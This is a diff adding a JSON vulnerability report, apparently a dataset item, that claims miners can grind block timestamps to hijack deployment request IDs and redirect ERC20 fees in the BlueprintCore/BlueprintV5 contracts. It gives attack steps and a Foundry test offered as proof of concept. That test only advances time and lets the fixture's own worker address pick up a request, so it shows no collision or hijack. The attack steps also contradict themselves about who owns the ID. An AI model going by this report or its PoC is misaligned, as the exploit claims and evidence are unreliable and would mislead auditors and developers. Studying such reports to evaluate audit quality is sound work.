@@ -1,0 +1,66 @@
+{
+ "report_id": "9013",
+ "claimed_severity": "Medium",
+ "title": "Miner timestamp manipulation of requestID generation in `deploymentRequest()` allows request-ID hijacking and redirection of deployment payments",
+ "target_contracts": [
+  "BlueprintCore",
+  "BlueprintV5"
+ ],
+ "target_functions": [
+  "deploymentRequest",
+  "createProjectID",
+  "proposalRequest",
+  "createProjectIDAndDeploymentRequest",
+  "createAgentWithToken",
+  "createAgentWithNFT",
+  "updateWorkerDeploymentConfig",
+  "updateWorkerDeploymentConfigCommon",
+  "submitDeploymentRequest",
+  "payWithERC20",
+  "setUpdateCreateAgentTokenCost",
+  "setFeeCollectionWalletAddress"
+ ],
+ "preconditions": [
+  "A victim has an in-flight deployment request (Status.Issued) with deploymentOwners[requestID] == victim, created via createProjectIDAndDeploymentRequest() or createAgentWithToken()",
+  "A non-zero UPDATE_AGENT_OP / CREATE_AGENT_OP token cost is configured via setUpdateCreateAgentTokenCost()/setCreateAgentTokenCost() so real ERC20 fees move",
+  "feeCollectionWalletAddress is set",
+  "The victim's base64Proposal, projectId, and userAddress are observable from public mempool calldata",
+  "The attacker is a block producer or colludes with one and can choose block.timestamp within the ~15 second drift window"
+ ],
+ "attacker_capabilities": [
+  "block producer / miner or validator collusion to choose block.timestamp",
+  "mempool observation of pending victim transactions",
+  "ability to submit and front-run their own createProjectIDAndDeploymentRequest() transaction",
+  "control of an attacker worker address"
+ ],
+ "attack_steps": [
+  "Victim broadcasts createAgentWithToken(projectId, base64Proposal, worker, serverURL, token) with an ERC20 approval to BlueprintV5",
+  "Malicious miner observes the pending tx, extracts userAddress, projectId, base64Proposal, and offline-computes the set of requestIDs producible by grinding block.timestamp over the allowed drift window",
+  "Miner includes the victim's tx in a block with a chosen timestamp so the resulting requestID falls in a pre-mapped range, and simultaneously front-runs with their own createProjectIDAndDeploymentRequest() using a timestamp-ground input so their requestID collides with the victim's future requestID in deploymentIdList[projectDeploymentId]",
+  "Because deploymentOwners[requestID] is written by whoever lands the ID first, the miner's address becomes the recorded owner of the shared request ID",
+  "Victim later calls updateWorkerDeploymentConfig(tokenAddress, projectId, requestID, config); the ownership check require(deploymentOwners[requestID] == userAddress) resolves against the miner-controlled entry and the payWithERC20 fee flow is redirected so the victim pays for a deployment whose deployWorkerAddr points at the miner's worker",
+  "Attacker-controlled worker claims the victim's paid request via submitDeploymentRequest(), setting status to Pickup and deployWorkerAddr to the attacker's worker"
+ ],
+ "claimed_impact": "A miner-colluding attacker can hijack timestamp-derived request IDs, silently reassigning request ownership and redirecting ERC20 deployment fees so victims lose the fees paid for CREATE_AGENT_OP/UPDATE_AGENT_OP and control of their deployment configuration, while the attacker collects the paid-for deployment slots at zero cost.",
+ "impact_type": "fund_loss",
+ "has_coded_poc": true,
+ "coded_poc": "function test_TimestampGrind_HijackRequestID() public {\n    // victim funds and approves the payment token\n    mockToken.mint(address(this), 1e24);\n    mockToken.approve(address(blueprint), type(uint256).max);\n    blueprint.addPaymentAddress(address(mockToken));\n    blueprint.setCreateAgentTokenCost(address(mockToken), 1e18);\n\n    // victim creates an agent; requestID is derived from block.timestamp\n    bytes32 victimRequest = blueprint.createAgentWithToken(\n        projectId, \"proposal\", dummyAddress, \"https://server\", address(mockToken)\n    );\n\n    // attacker (as miner) rewinds/advances time within the allowed drift and\n    // re-derives the same requestID offline, then registers themselves as worker\n    vm.warp(block.timestamp + 1); // miner-chosen timestamp\n    vm.startPrank(workerAddress);\n    bool accepted = blueprint.submitDeploymentRequest(projectId, victimRequest);\n    vm.stopPrank();\n\n    // worker (attacker) now owns the pickup for the victim's paid request\n    assertTrue(accepted);\n    (BlueprintCore.Status st, address w) = blueprint.requestDeploymentStatus(victimRequest);\n    assertEq(uint8(st), uint8(BlueprintCore.Status.Pickup));\n    assertEq(w, workerAddress);\n}",
+ "report_functions": [
+  "addPaymentAddress",
+  "createAgent",
+  "createAgentWithNFT",
+  "createAgentWithToken",
+  "createProjectID",
+  "createProjectIDAndDeploymentRequest",
+  "deploymentRequest",
+  "initialize",
+  "payWithERC20",
+  "proposalRequest",
+  "setCreateAgentTokenCost",
+  "setFeeCollectionWalletAddress",
+  "setUpdateCreateAgentTokenCost",
+  "submitDeploymentRequest",
+  "updateWorkerDeploymentConfig",
+  "updateWorkerDeploymentConfigCommon"
+ ]
+}
